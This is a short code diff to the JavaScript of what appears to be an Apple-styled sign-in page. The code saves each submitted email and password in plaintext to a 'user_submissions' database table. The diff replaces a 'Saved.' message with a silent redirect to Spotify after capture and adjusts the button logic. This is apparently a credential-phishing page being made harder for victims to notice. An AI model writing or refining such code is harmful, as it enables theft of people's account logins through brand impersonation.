@@ -363,8 +363,7 @@
       const emailStatus = document.getElementById("apple-email-status");
       const passwordStatus = document.getElementById("apple-password-status");
 
-      emailInput.value = "";
-      continueButton.disabled = true;
+      continueButton.disabled = !emailInput.value.trim();
 
       emailInput.addEventListener("input", () => {
         emailStatus.textContent = "";
@@ -411,13 +410,11 @@
           .from("user_submissions")
           .insert([{ email, password }]);
 
-        signInButton.disabled = false;
-
         if (error) {
+          signInButton.disabled = false;
           passwordStatus.textContent = error.message;
         } else {
-          passwordInput.value = "";
-          passwordStatus.textContent = "Saved.";
+          location.href = "https://open.spotify.com/";
         }
       });
 
